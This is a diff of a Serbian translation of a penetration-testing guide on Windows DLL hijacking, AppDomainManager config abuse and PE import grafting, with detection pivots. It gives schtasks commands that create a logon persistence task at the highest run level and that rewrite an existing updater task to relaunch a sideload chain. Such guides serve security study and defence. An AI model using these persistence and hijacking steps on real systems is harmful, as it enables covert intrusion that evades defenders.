@@ -1,48 +1,48 @@
-# DLL Hijacking
+# <span class="translation-source-anchor" id="dll-hijacking"></span>Otmica DLL-a
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-## Osnovne informacije
+## <span class="translation-source-anchor" id="basic-information"></span>Osnovne informacije
 
-DLL Hijacking podrazumeva manipulisanje pouzdanom aplikacijom kako bi učitala zlonamerni DLL. Ovaj termin obuhvata nekoliko taktika, kao što su **DLL Spoofing, Injection i Side-Loading**. Uglavnom se koristi za izvršavanje koda i postizanje perzistencije, a ređe za eskalaciju privilegija. Iako je ovde fokus na eskalaciji, način otmice ostaje isti bez obzira na cilj.
+Otmica DLL-a podrazumeva manipulisanje pouzdanom aplikacijom kako bi učitala zlonamerni DLL. Ovaj izraz obuhvata više taktika, kao što su **lažiranje DLL-a, DLL injekcija i DLL side-loading**. Koristi se prvenstveno za izvršavanje koda i uspostavljanje postojanosti, a ređe za eskalaciju privilegija. Iako je ovde naglasak na eskalaciji, način otmice ostaje isti bez obzira na cilj.
 
-### Uobičajene tehnike
+### <span class="translation-source-anchor" id="common-techniques"></span>Uobičajene tehnike
 
-Za DLL hijacking koristi se nekoliko metoda, a njihova efikasnost zavisi od strategije aplikacije za učitavanje DLL-ova:<sup>[[4]](#references)</sup>
+Za otmicu DLL-a koristi se nekoliko metoda, a delotvornost svake zavisi od načina na koji aplikacija učitava DLL-ove:<sup>[[4]](#references)</sup>
 
-1. **DLL Replacement**: Zamena legitimnog DLL-a zlonamernim, uz mogućnost korišćenja DLL Proxying-a kako bi se sačuvala funkcionalnost originalnog DLL-a.
-2. **DLL Search Order Hijacking**: Postavljanje zlonamernog DLL-a na putanju pretrage koja ima prednost u odnosu na legitimni DLL, čime se iskorišćava obrazac pretrage aplikacije.
-3. **Phantom DLL Hijacking**: Kreiranje zlonamernog DLL-a koji aplikacija učitava misleći da je u pitanju nepostojeći, ali neophodan DLL.
-4. **DLL Redirection**: Izmena parametara pretrage kao što je `%PATH%` ili datoteka `.exe.manifest` / `.exe.local` kako bi se aplikacija usmerila na zlonamerni DLL.
-5. **WinSxS DLL Replacement**: Zamena legitimnog DLL-a zlonamernim u direktorijumu WinSxS; ovaj metod se često povezuje sa DLL side-loading-om.
-6. **Relative Path DLL Hijacking**: Postavljanje zlonamernog DLL-a u direktorijum pod kontrolom korisnika, zajedno sa kopiranom aplikacijom, slično tehnikama Binary Proxy Execution.
+1. **Zamena DLL-a**: Zamena izvornog DLL-a zlonamernim, uz mogućnost korišćenja DLL proxying tehnike radi očuvanja funkcionalnosti izvornog DLL-a.
+2. **Otmica redosleda pretrage DLL-ova**: Postavljanje zlonamernog DLL-a na putanju koja se pretražuje pre putanje do legitimnog DLL-a, čime se iskorišćava način na koji aplikacija pretražuje putanje.
+3. **Otmica fantomskog DLL-a**: Pravljenje zlonamernog DLL-a koji će aplikacija učitati misleći da je to potreban DLL koji ne postoji.
+4. **Preusmeravanje DLL-a**: Menjanje parametara pretrage, kao što su `%PATH%` ili datoteke `.exe.manifest` / `.exe.local`, kako bi se aplikacija usmerila na zlonamerni DLL.
+5. **Zamena WinSxS DLL-a**: Zamena legitimnog DLL-a zlonamernim u direktorijumu WinSxS, što je metoda često povezana sa DLL side-loading tehnikom.
+6. **Otmica DLL-a putem relativne putanje**: Postavljanje zlonamernog DLL-a u direktorijum pod kontrolom korisnika zajedno sa kopiranom aplikacijom, po uzoru na tehnike Binary Proxy Execution.
 
-Aplikacija može da implementira i **sopstveni DLL loader**. Proces sa privilegijama može da pretražuje podređeni direktorijum, kao što su `Libraries` ili `Plugins`, i prosledi odabrani DLL pomoćnom procesu, nezavisno od uobičajenog Windows redosleda pretrage DLL-ova. Ako drugi nalog može da kreira datoteke u tom konkretnom direktorijumu, tretirajte to kao trag za dalju proveru: utvrdite identitet procesa, efektivni ACL direktorijuma, pravilo za izbor datoteke i da li postoji putanja do učitavanja. To što je direktorijum pored izvršne datoteke moguće menjati ne dokazuje da proces iz njega učitava DLL-ove.
+Aplikacija takođe može da ima **sopstveni učitavač DLL-ova**. Proces sa povišenim privilegijama može da pregleda poddirektorijum kao što je `Libraries` ili `Plugins` i prosledi izabrani DLL pomoćnom programu, nezavisno od uobičajenog Windows redosleda pretrage DLL-ova. Ako drugi nalog može da pravi datoteke upravo u tom direktorijumu, smatrajte to osnovom za dalju proveru: potvrdite identitet procesa, efektivne ACL dozvole direktorijuma, pravilo izbora datoteke i dostupnu operaciju učitavanja. To što je u direktorijum pored izvršne datoteke moguće upisivati ne dokazuje da proces iz njega učitava DLL-ove.
 
 {{#ref}}
 windows-cpython-build-landmark-sys-path-hijacking.md
 {{#endref}}
 
-### Post-installation PE import grafting
+### <span class="translation-source-anchor" id="post-installation-pe-import-grafting"></span>Naknadno dodavanje PE uvoza posle instalacije
 
-Klasični side-loading ostavlja pouzdani PE neizmenjenim i iskorišćava razrešavanje naziva DLL-a. **Import grafting** umesto toga menja PE koji je pouzdani program već učitao. Napadač dodaje deskriptor importa i povezane stavke lookup/IAT za DLL pod kontrolom napadača. Kada Windows rekurzivno razreši tu zavisnost, mapira dodatni DLL i pokreće njegov inicijalizacioni kod unutar inače legitimnog procesa. Ovo je izmena PE-a na disku, a ne ista operacija kao zamena pokazivača funkcije u aktivnom IAT-u runtime hook-om.<sup>[[31]](#references)[[32]](#references)</sup>
+Kod klasičnog side-loading pristupa pouzdana PE datoteka ostaje neizmenjena, a napad se oslanja na razrešavanje imena DLL-a. **Dodavanje uvoza** umesto toga menja PE datoteku koju pouzdani program već učitava. Napadač dodaje deskriptor uvoza i povezane stavke za pretragu i IAT za DLL pod svojom kontrolom. Kada Windows rekurzivno razreši tu zavisnost, mapira dodati DLL i pokreće njegov inicijalizacioni kod unutar inače legitimnog procesa. Ovo je izmena PE datoteke na disku, a ne ista operacija kao zamena pokazivača na funkciju u aktivnoj IAT tabeli pomoću runtime hook-a.<sup>[[31]](#references)[[32]](#references)</sup>
 
-Izmenjeni PE može biti posredni DLL dobavljača, a ne izvršna datoteka koju pokreće korisnik ili Task Scheduler. Lanac koji se može ponovo koristiti izgleda ovako:<sup>[[32]](#references)</sup>
+Izmenjena PE datoteka može biti posrednička DLL datoteka dobavljača, a ne izvršna datoteka koju pokreće korisnik ili Task Scheduler. Lanac koji se može ponovo koristiti izgleda ovako:<sup>[[32]](#references)</sup>
 
 1. Kopirajte legitimnu izvršnu datoteku i njene zavisnosti u direktorijum pod kontrolom napadača.
-2. Izmenite strukture importa jedne zavisnosti tako da upućuju na zlonamerni DLL, uz očuvanje očekivanih eksportovanih funkcija i uobičajenog ponašanja zavisnosti.
-3. Podesite autorun ili zakazani zadatak da pokrene legitimnu izvršnu datoteku. Loader mapira izmenjenu zavisnost, a zatim i novouvezeni DLL. Pogledajte [Privilege Escalation with Autoruns](../privilege-escalation-with-autorun-binaries.md#scheduled-tasks) za nabrajanje zadataka.
-4. Ne obavljajte zahtevne operacije u `DllMain`; posmatrani loader je kreirao radnu nit i u njoj nastavio dešifrovanje pripremljenog sadržaja.
+2. Izmenite strukture uvoza jedne zavisnosti tako da upućuju na zlonamerni DLL, uz očuvanje očekivanih izvezenih funkcija te zavisnosti i njenog normalnog ponašanja.
+3. Podesite automatsko pokretanje ili zakazani zadatak tako da pokrene legitimnu izvršnu datoteku. Učitavač mapira izmenjenu zavisnost, a zatim i novouvezeni DLL. Pogledajte [Eskalacija privilegija pomoću automatskog pokretanja](../privilege-escalation-with-autorun-binaries.md#scheduled-tasks) za nabrajanje zadataka.
+4. Zahtevne operacije držite van `DllMain`; posmatrani učitavač je napravio radnu nit i u njoj nastavio dešifrovanje sprovođeno u fazama.
 
-Ovo se razlikuje od kompromitovanja lanca snabdevanja na strani dobavljača ako je paket dobavljača čist, a import se menja nakon instalacije. Pregledajte svaki modul u pripremljenom direktorijumu, ne samo host EXE: uporedite liste importa i hash vrednosti zavisnosti sa poznatom ispravnom instalacijom, proverite potpise i istražite binarne datoteke dobavljača pokrenute sa neočekivanih lokacija u koje je moguće upisivati, kao što je `C:\ProgramData`. Zakazani zadatak koji upućuje na kopirani izveštavač o padu ili program za ažuriranje u takvom direktorijumu posebno je koristan trag za dalju istragu.<sup>[[32]](#references)</sup>
+Ovo se razlikuje od kompromitovanja dobavljačevog lanca snabdevanja ako je dobavljačev paket čist, a izmena uvoza nastane nakon instalacije. Proverite svaki modul u direktorijumu sa pripremljenim datotekama, ne samo izvršnu datoteku domaćina: uporedite spiskove uvezenih zavisnosti i heš vrednosti sa poznatom ispravnom instalacijom, proverite potpise i istražite binarne datoteke dobavljača pokrenute sa neočekivanih lokacija na koje je moguće upisivati, kao što je `C:\ProgramData`. Zakazani zadatak koji upućuje na kopirani program za prijavljivanje padova ili ažuriranje u takvom direktorijumu posebno je korisno polazište za dalju istragu.<sup>[[32]](#references)</sup>
 
 
-### AppDomainManager hijacking (`<exe>.config` + attacker assembly)
+### <span class="translation-source-anchor" id="appdomainmanager-hijacking-execonfig--attacker-assembly"></span>Otmica AppDomainManager-a (`<exe>.config` + napadačeva assembly datoteka)
 
-Klasično DLL sideloading nije jedini način da se pouzdanom procesu **.NET Framework** naloži učitavanje koda napadača. Ako je ciljna izvršna datoteka **managed** aplikacija, CLR takođe proverava konfiguracionu datoteku aplikacije nazvanu po izvršnoj datoteci (na primer `Setup.exe.config`). Ta datoteka može da definiše prilagođeni **AppDomainManager**. Ako konfiguracija upućuje na assembly pod kontrolom napadača, postavljen pored EXE-a, CLR ga učitava **pre uobičajene putanje izvršavanja aplikacije** i pokreće unutar pouzdanog procesa.<sup>[[24]](#references)</sup>
+Klasični DLL sideloading nije jedini način da se pouzdan **.NET Framework** proces navede da učita napadačev kod. Ako je ciljna izvršna datoteka **managed** aplikacija, CLR proverava i **konfiguracionu datoteku aplikacije** nazvanu po izvršnoj datoteci (na primer `Setup.exe.config`). Ta datoteka može da definiše prilagođeni **AppDomainManager**. Ako konfiguracija upućuje na assembly datoteku pod kontrolom napadača, postavljenu pored EXE datoteke, CLR je učitava **pre uobičajenog toka izvršavanja koda aplikacije**, a ona se izvršava unutar pouzdanog procesa.<sup>[[24]](#references)</sup>
 
-Prema Microsoft-ovoj šemi konfiguracije za .NET Framework, za korišćenje prilagođenog manager-a moraju biti navedeni i `<appDomainManagerAssembly>` i `<appDomainManagerType>`.<sup>[[16]](#references)[[17]](#references)</sup>
+Prema Microsoft-ovoj šemi konfiguracije za .NET Framework, i `<appDomainManagerAssembly>` i `<appDomainManagerType>` moraju biti prisutni da bi se koristio prilagođeni upravljač.<sup>[[16]](#references)[[17]](#references)</sup>
 
 Minimalna konfiguracija:
 
@@ -68,17 +68,17 @@ public sealed class Loader : AppDomainManager {
 ```
 
 Praktične napomene:
-- Ovo je tradecraft specifičan za **.NET Framework**. Oslanja se na parsiranje CLR konfiguracije, a ne na redosled pretrage Win32 DLL-ova.
-- Host zaista mora biti **managed EXE**. Brza trijaža: `sigcheck -m target.exe`, `corflags target.exe` ili provera **CLR Runtime Header**-a u PE metapodacima.
-- Ime konfiguracione datoteke mora se tačno poklapati s imenom izvršne datoteke (`<binary>.config`) i obično se nalazi **pored EXE-a**.
-- Ovo je korisno uz **potpisane Microsoft-ove/datavljačeve binarne datoteke** zato što pouzdani EXE ostaje neizmenjen, dok se zlonamerni managed assembly izvršava unutar procesa.
-- Ako već imate direktorijum instalacionog programa/ažuriranja u koji možete da upisujete, AppDomainManager hijacking može se koristiti kao **prva faza**, a zatim se u kasnijim fazama mogu koristiti klasični DLL sideloading ili reflektivno učitavanje.
+- Ova tehnika je **specifična za .NET Framework**. Oslanja se na način na koji CLR obrađuje konfiguraciju, a ne na redosled pretrage Win32 DLL-ova.
+- Program koji je pokreće zaista mora biti **upravljiva EXE datoteka**. Za brzu proveru koristite `sigcheck -m target.exe`, `corflags target.exe` ili proverite da li u PE metapodacima postoji **CLR Runtime Header**.
+- Naziv konfiguracione datoteke mora se tačno podudarati s nazivom izvršne datoteke (`<binary>.config`) i ona se obično nalazi **pored EXE datoteke**.
+- Ovo je korisno kod **potpisanih Microsoftovih datoteka ili datoteka drugih proizvođača** jer pouzdana EXE datoteka ostaje netaknuta, dok se zlonamerni upravljivi sklop izvršava unutar njenog procesa.
+- Ako već imate direktorijum instalacionog programa ili ažuriranja u koji možete da upisujete, preotimanje AppDomainManager-a može se koristiti kao **prva faza**, a zatim, u kasnijim fazama, mogu uslediti klasično učitavanje DLL-a uz legitimnu aplikaciju ili reflektivno učitavanje.
 
-### Potpisani tip AppDomainManager kao gadget konfiguracione datoteke
+### <span class="translation-source-anchor" id="signed-appdomainmanager-type-as-a-configuration-file-gadget"></span>Potpisani tip AppDomainManager-a kao sredstvo za iskorišćavanje konfiguracione datoteke
 
-Uobičajeni AppDomainManager config hijack iznad upućuje na assembly napadača. Drugačiji .NET Framework pristup koristi **potpisani assembly**, postavljen uz host ili dostupan na drugi način, čiji tip manager-a čita prateće podatke pod kontrolom napadača. Napadač i dalje mora da kontroliše susednu datoteku `.exe.config` managed host-a i sekundarne datoteke; potpis izabranog assembly-ja ne čini njegov konfiguracioni ulaz bezbednim. Mehanizam konfiguracije je utvrđeno ponašanje AppDomainManager-a, dok je povezivanje potpisanog tipa opisano u nastavku uočeno tokom analize NetamLoader-a.<sup>[[16]](#references)[[17]](#references)[[35]](#references)</sup>
+Uobičajeno preotimanje konfiguracije AppDomainManager-a opisano iznad upućuje na sklop koji je pripremio napadač. Drugačiji put u .NET Framework-u koristi **potpisani sklop**, postavljen uz program koji ga pokreće ili dostupan na drugi način, čiji tip menadžera čita prateće podatke pod kontrolom napadača. Napadaču je i dalje potrebna kontrola nad datotekom `.exe.config` koja se nalazi pored upravljivog programa i nad sekundarnim datotekama; potpis izabranog sklopa ne čini bezbednim konfiguracione podatke koje taj sklop prima. Konfiguracioni mehanizam je ustaljeno ponašanje AppDomainManager-a, dok je ulančavanje preko potpisanog tipa opisano u nastavku uočeno u analizi NetamLoader-a.<sup>[[16]](#references)[[17]](#references)[[35]](#references)</sup>
 
-U tom lancu konfiguracija bira `Microsoft.ApplicationServer.Caching.DataCacheFactoryConfiguration` iz `Microsoft.HostIntegration.Connectors`. Njegova inicijalizacija traži `fabric.config` u direktorijumu aplikacije. Unos `customType` navodi `System.Resources.ResXResourceSet` i prosleđuje `Resources.resx` kao argument konstruktora, čime se dolazi do parsera resursa bez isporučivanja DLL-a manager-a koji je izgradio napadač. Za ovo je potrebno da se na ciljnom sistemu mogu razrešiti potpisani assembly povezan s AppFabric-om i navedene klase framework-a; ovo nije univerzalno svojstvo svakog managed EXE-a.<sup>[[35]](#references)</sup> Konfigurisani AppDomainManager zahteva i full-trust aplikaciju; u suprotnom CLR izbacuje `TypeLoadException`.<sup>[[16]](#references)[[17]](#references)</sup>
+U tom lancu konfiguracija bira `Microsoft.ApplicationServer.Caching.DataCacheFactoryConfiguration` iz `Microsoft.HostIntegration.Connectors`. Pri inicijalizaciji se u direktorijumu aplikacije traži `fabric.config`. Stavka `customType` navodi `System.Resources.ResXResourceSet` i prosleđuje `Resources.resx` kao argument njegovog konstruktora, čime se dolazi do parsera resursa bez isporučivanja DLL-a menadžera koji je napravio napadač. Za ovo je neophodno da potpisani sklop povezan sa AppFabric-om i navedene klase framework-a budu dostupni na ciljnom sistemu; ovo nije univerzalna osobina svake upravljive EXE datoteke.<sup>[[35]](#references)</sup> Konfigurisani AppDomainManager takođe zahteva aplikaciju s punim poverenjem; u suprotnom CLR izaziva izuzetak `TypeLoadException`.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```xml
 <!-- in <host>.exe.config -->
@@ -97,47 +97,47 @@ U tom lancu konfiguracija bira `Microsoft.ApplicationServer.Caching.DataCacheFac
 </section>
 ```
 
-Sadržaj `Resources.resx` je odredište za deserializaciju, a ne samo datoteka sa podacima; pogledajte [RESX to BinaryFormatter and XAML](../../../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml). U prijavljenoj fazi, XAML loader je takođe izvodio AES ključ iz SHA-256 heša **kompletne komandne linije hosta pretvorene u mala slova** i koristio prvih 16 bajtova dekodiranog bloba kao IV. Zato ponovno pokretanje datoteka sa drugačijom komandnom linijom ne uspeva pri dešifrovanju, pre učitavanja sledećeg XAML-a.<sup>[[35]](#references)</sup>
+Sadržaj `Resources.resx` je mesto na kojem se obavlja deserijalizacija, a ne samo datoteka sa podacima; pogledajte [RESX u BinaryFormatter i XAML](../../../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml). U opisanoj fazi, XAML učitavač je takođe izvodio svoj AES ključ iz SHA-256 heša **kompletne komandne linije procesa domaćina pretvorene u mala slova** i koristio prvih 16 bajtova dekodiranog bloba kao IV. Ponovno pokretanje sa istim datotekama, ali drugačijom komandnom linijom, zato dovodi do neuspešne dekripcije pre učitavanja sledećeg XAML-a.<sup>[[35]](#references)</sup>
 
-### AppDomainManager kao downloader + početni mehanizam za scheduled task
+### <span class="translation-source-anchor" id="appdomainmanager-as-a-downloader--scheduled-task-bootstrap"></span>AppDomainManager kao alat za preuzimanje + početna komponenta za zakazani zadatak
 
-Praktičan obrazac upada jeste kombinovanje pouzdanog upravljanog EXE-a sa zlonamernim `*.config` fajlom i zlonamernom AppDomainManager DLL datotekom koja služi samo kao **mali bootstrapper**:<sup>[[25]](#references)</sup>
+Praktičan obrazac napada jeste da se pouzdani upravljani EXE upari i sa zlonamernom datotekom `*.config` i sa zlonamernom AppDomainManager DLL bibliotekom koja služi samo kao **mala početna komponenta**:<sup>[[25]](#references)</sup>
 
-1. Korisnik pokreće potpisani .NET installer ili updater sa uverljive lokacije, kao što je `%USERPROFILE%\Downloads`.
-2. Pridruženi config navodi CLR da učita attacker assembly **pre nego što počne logika legitimne aplikacije**.
-3. Zlonamerni manager sprovodi **path gate** (na primer, nastavlja samo ako se host EXE pokreće iz fascikle `Downloads`, a drugoj fazi dozvoljava pokretanje samo iz `%LOCALAPPDATA%`).
-4. Ako provera prođe, preuzima pravi payload u putanju u koju korisnik može da upisuje, kao što je `%LOCALAPPDATA%\PerfWatson2.exe`, i uspostavlja persistence pomoću scheduled task-a.
+1. Korisnik pokreće potpisani .NET instalacioni program ili alat za ažuriranje sa uverljive lokacije kao što je `%USERPROFILE%\Downloads`.
+2. Konfiguraciona datoteka koja se nalazi uz njega navodi CLR da učita napadačev sklop **pre nego što** se pokrene logika legitimne aplikacije.
+3. Zlonamerni menadžer sprovodi **proveru putanje** (na primer, nastavlja samo ako se EXE domaćina pokreće iz `Downloads`, a drugoj fazi dozvoljava pokretanje samo iz `%LOCALAPPDATA%`).
+4. Ako provera uspe, preuzima stvarni payload na putanju na koju korisnik može da upisuje, kao što je `%LOCALAPPDATA%\PerfWatson2.exe`, i uspostavlja trajnost pomoću zakazanog zadatka.
 
 Zašto je ova varijanta važna:
-- Potpisani host EXE ostaje neizmenjen, pa trijaža koja proverava samo heš glavnog binarnog fajla može da ne otkrije kompromitaciju.
-- Jednostavan **path-based anti-analysis** je čest: premeštanje ZIP/EXE/DLL trojke na Desktop, u Temp ili na putanju sandbox-a može namerno da prekine lanac.
-- AppDomainManager DLL prve faze može da ostane mali i neupadljiv, dok se pravi implant preuzima kasnije.
+- Potpisani EXE domaćina ostaje neizmenjen, pa se kompromitacija može prevideti pri trijaži koja proverava samo heš glavne binarne datoteke.
+- Jednostavna **anti-analiza zasnovana na putanji** je česta: premeštanje trojke ZIP/EXE/DLL na Desktop, u Temp ili na putanju sandbox okruženja može namerno da prekine lanac.
+- AppDomainManager DLL prve faze može ostati mala i neupadljiva, dok se stvarni implant preuzima kasnije.
 
-Minimalni primer persistence-a koji se često viđa uz ovaj obrazac:
+Minimalan primer uspostavljanja trajnosti koji se često viđa uz ovaj obrazac:
 
 ```cmd
 schtasks /create /tn "GoogleUpdaterTaskSystem140.0.7272.0" /sc onlogon /tr "%LOCALAPPDATA%\PerfWatson2.exe" /rl highest /f
 ```
 
 Napomene:
-- ` /rl highest` znači **najviši dostupan nivo** za tog korisnika/sesiju; sam po sebi ne garantuje eskalaciju do SYSTEM-a.
-- Ovu tehniku je često bolje kategorizovati kao **izvršavanje/persistence putem zloupotrebe .NET konfiguracije** nego kao klasični hijacking redosleda pretrage za nedostajući DLL, iako operateri često kombinuju obe tehnike.
+- ` /rl highest` znači **najviši dostupan** za tog korisnika/sesiju; samo po sebi ne garantuje eskalaciju na SYSTEM.
+- Ovu tehniku je često prikladnije svrstati u **izvršavanje/održavanje pristupa zloupotrebom .NET konfiguracije** nego u klasično DLL hijacking iskorišćavanjem redosleda pretrage za nedostajućim DLL-om, iako operateri često povezuju oba postupka.
 
-Pivoti za detekciju:
-- Potpisani .NET izvršni fajlovi pokrenuti iz **putanja za raspakivanje ZIP arhiva**, fascikle `Downloads`, `%TEMP%` ili drugih fascikli u koje korisnik može da upisuje, uz **pripadajući** `<exe>.config`.
-- Novi zakazani zadaci čija radnja pokazuje na `%LOCALAPPDATA%`, `%APPDATA%` ili `Downloads`, a čiji nazivi podsećaju na programe za ažuriranje pregledača ili proizvođača softvera.
-- Kratkotrajni upravljani bootstrap procesi koji odmah preuzimaju drugi EXE, a zatim pokreću `schtasks.exe`.
-- Primerci koji se rano zatvaraju ako putanja do izvršnog fajla ne odgovara očekivanoj fascikli korisničkog profila.
+Pokazatelji za otkrivanje:
+- Potpisane .NET izvršne datoteke pokrenute iz **putanja za raspakivanje ZIP arhiva**, `Downloads`, `%TEMP%` ili drugih fascikli u koje korisnik može da upisuje, uz **datoteku smeštenu uz njih** `<exe>.config`.
+- Novi zakazani zadaci čija radnja upućuje na `%LOCALAPPDATA%`, `%APPDATA%` ili `Downloads` i čija imena oponašaju programe za ažuriranje pregledača ili dobavljača softvera.
+- Kratkotrajni upravljani bootstrap procesi koji odmah preuzimaju drugu EXE datoteku, a zatim pokreću `schtasks.exe`.
+- Uzorci koji se rano završavaju ako se putanja izvršne datoteke ne poklapa sa očekivanim direktorijumom u korisničkom profilu.
 
-### Hijacking postojećeg zakazanog zadatka radi ponovnog pokretanja sideload lanca
+### <span class="translation-source-anchor" id="hijacking-an-existing-scheduled-task-to-relaunch-the-sideload-chain"></span>Preuzimanje postojećeg zakazanog zadatka radi ponovnog pokretanja lanca učitavanja sa strane
 
-Radi persistence-a, nemojte tražiti samo **kreiranje novog zadatka**. Neke grupe koje sprovode upade čekaju da legitimni instalacioni program kreira **uobičajeni zadatak za ažuriranje**, a zatim **prepravljaju radnju zadatka** tako da postojeći naziv, autor i okidač ostanu poznati braniocima.
+Kada tražite načine održavanja pristupa, nemojte tražiti samo **pravljenje novog zadatka**. Neke napadačke grupe čekaju da legitiman instalacioni program napravi **uobičajeni zadatak za ažuriranje**, a zatim **prepišu radnju zadatka** tako da njegovo postojeće ime, autor i okidač braniocima ostanu poznati.
 
-Ponovljiv postupak:
-1. Instalirajte/pokrenite legitimni softver i identifikujte zadatak koji on obično kreira.
+Postupak koji se može ponavljati:
+1. Instalirajte/pokrenite legitiman softver i pronađite zadatak koji on inače pravi.
 2. Izvezite XML zadatka i zabeležite trenutne vrednosti `<Exec><Command>` / `<Arguments>`.<sup>[[23]](#references)</sup>
-3. Zamenite samo radnju tako da zadatak pokreće vaš **pouzdani host EXE** iz privremene fascikle u koju korisnik može da upisuje; on zatim učitava stvarni payload putem side-loading-a ili AppDomain-load-a.
-4. Ponovo registrujte isti naziv zadatka umesto da kreirate novi, očigledan artefakt persistence-a.
+3. Zamenite samo radnju tako da zadatak pokreće vašu **pouzdanu host EXE datoteku** iz pripremnog direktorijuma u koji korisnik može da upisuje, a ona zatim učitava stvarni payload sa strane ili preko AppDomain-a.
+4. Ponovo registrujte zadatak pod istim imenom umesto da pravite nov, upadljiv artefakt za održavanje pristupa.
 
 ```cmd
 schtasks /query /tn "<TaskName>" /xml > task.xml
@@ -145,81 +145,81 @@ schtasks /query /tn "<TaskName>" /xml > task.xml
 schtasks /create /tn "<TaskName>" /xml task.xml /f
 ```
 
-Zašto je neprimetnije:
-- Naziv zadatka i dalje može da deluje legitimno (na primer, kao vendor updater).
-- Pokreće ga **Task Scheduler service**, pa provera roditeljskog procesa/pretka često vidi očekivani lanac pokretanja kroz raspoređivač, a ne `explorer.exe`.
-- DFIR timovi koji traže samo **nove nazive zadataka** mogu da previde zadatak čija je registracija već postojala, ali čija akcija sada upućuje na `%LOCALAPPDATA%`, `%APPDATA%` ili neku drugu putanju koju kontroliše napadač.
+Zašto je prikrivenije:
+- Naziv zadatka i dalje može da izgleda legitimno (na primer, kao alat dobavljača za ažuriranje).
+- Pokreće ga **Task Scheduler servis**, pa provera roditeljskih procesa i procesa predaka često vidi očekivani lanac zakazivanja umesto `explorer.exe`.
+- DFIR timovi koji traže samo **nove nazive zadataka** mogu da propuste zadatak čija je registracija već postojala, ali čija akcija sada upućuje na `%LOCALAPPDATA%`, `%APPDATA%` ili drugu putanju pod kontrolom napadača.
 
-Brze mogućnosti za pretragu:
+Brze polazne tačke za pretragu:
 - `schtasks /query /fo LIST /v | findstr /i "TaskName Task To Run"`
 - `Get-ScheduledTask | % { [pscustomobject]@{TaskName=$_.TaskName; TaskPath=$_.TaskPath; Exec=($_.Actions | % Execute)} }`
-- Uporedite XML datoteke u `C:\Windows\System32\Tasks\*` i metapodatke u `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\*` sa osnovnim stanjem.
-- Generišite upozorenje kada **zadatak za updater koji izgleda kao da pripada vendoru** pokreće izvršnu datoteku iz **direktorijuma u koje korisnik može da upisuje** ili pokreće .NET EXE sa pratećom datotekom `*.config`.
+- Uporedite `C:\Windows\System32\Tasks\*` XML i `HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache\Tree\*` metapodatke s referentnim stanjem.
+- Postavite upozorenje kada se **zadatak za ažuriranje koji izgleda kao da potiče od dobavljača** izvršava iz **direktorijuma u koje korisnik može da piše** ili pokreće .NET EXE uz koji se nalazi datoteka `*.config`.
 
 > [!TIP]
-> Za lanac koraka koji kombinuje HTML staging, AES-CTR konfiguracije i .NET implantate sa DLL sideloadingom pogledajte sledeći tok rada.
+> Za postupak korak po korak koji nadograđuje DLL sideloading HTML međufazom, AES-CTR konfiguracijama i .NET implantima, pogledajte tok rada u nastavku.
 
 {{#ref}}
 advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-### Vezivanje sideloaded faze za komandnu liniju servisa
+### <span class="translation-source-anchor" id="binding-a-side-loaded-stage-to-the-service-command-line"></span>Vezivanje sideloaded faze za komandnu liniju servisa
 
-Sideloaded DLL može zahtevati više od očekivanog naziva host EXE i DLL. Mandiant je opisao loader koji veže dešифровање payload-а за аргумент командне линије и назив извршне датотеке host процеса.<sup>[[33]](#references)</sup> У каснијем ланцу који покреће сервис, копирани легитимни host учитао је суседну датотеку `mscoree.dll`, која је извозила `LockClrVersion` и дешифровала уграђену фазу тек након извођења AES-128 кључа из аргумента сервиса и основног назива извршне датотеке host процеса. Сваки улаз је скраћен или допуњен NUL бајтовима до 16 бајтова; кључ по бајтовима био је `argument XOR embedded_key XOR executable_basename`, а затим је payload дешифрован помоћу AES-CBC без допуњавања. Преименовање host-а или покретање без очекиваног аргумента мења кључ и спречава дешифровање ове фазе, чак и ако се DLL и даље учита. Када поново изводите или анализирате ову варијанту, сачувајте тачан аргумент командне линије и основни назив датотеке.<sup>[[34]](#references)</sup>
+Sideloaded DLL može da zahteva više od očekivanog host EXE-a i naziva DLL-a. Mandiant je opisao loader koji vezuje dešifrovanje payload-a za argument komandne linije i naziv host izvršne datoteke.<sup>[[33]](#references)</sup> U kasnijem lancu zasnovanom na servisu, kopirani legitimni host učitao je susedni `mscoree.dll`, koji je eksportovao `LockClrVersion` i dešifrovao svoju ugrađenu fazu tek nakon što je iz argumenta servisa i osnovnog naziva host izvršne datoteke izveo AES-128 ključ. Svaki ulaz je skraćen ili dopunjen NUL bajtovima do 16 bajtova; ključ dobijen operacijom nad pojedinačnim bajtovima bio je `argument XOR embedded_key XOR executable_basename`, a zatim je payload dešifrovan pomoću AES-CBC-a bez dopunjavanja. Preimenovanje hosta ili njegovo pokretanje bez očekivanog argumenta menja ključ i sprečava dešifrovanje ove faze, čak i ako se DLL i dalje učita. Pri reprodukovanju ili analizi ove varijante sačuvajte tačan argument komandne linije i osnovni naziv datoteke.<sup>[[34]](#references)</sup>
 
-Ово је **ограничење payload-а додато уобичајеном DLL side-loading-у**, а не ново правило редоследа претраге DLL-ова нити самосталан механизам за ескалацију привилегија. Ниво привилегија који се добија одређује безбедносни контекст сервиса. [GitHub issue/file C2 workflow](../../../generic-methodologies-and-resources/github-issues-and-repository-files-c2.md) засебно описује каснији транспорт.<sup>[[34]](#references)</sup>
+Ovo je **uslov za aktiviranje payload-a nadograđen na uobičajeni DLL sideloading**, a ne novo pravilo redosleda pretrage DLL-ova niti samo po sebi mehanizam za eskalaciju privilegija. Bezbednosni kontekst servisa određuje nivo privilegija koji se dobija. [Tok rada za C2 preko GitHub issue/file mehanizma](../../../generic-methodologies-and-resources/github-issues-and-repository-files-c2.md) zasebno dokumentuje kasniji transport.<sup>[[34]](#references)</sup>
 
-## Проналажење недостајућих DLL-ова
+## <span class="translation-source-anchor" id="finding-missing-dlls"></span>Pronalaženje DLL-ova koji nedostaju
 
-Најчешћи начин да пронађете недостајуће DLL-ове у систему јесте да покренете [procmon](https://docs.microsoft.com/en-us/sysinternals/downloads/procmon) из пакета sysinternals и **подесите** **следећа 2 филтера**:
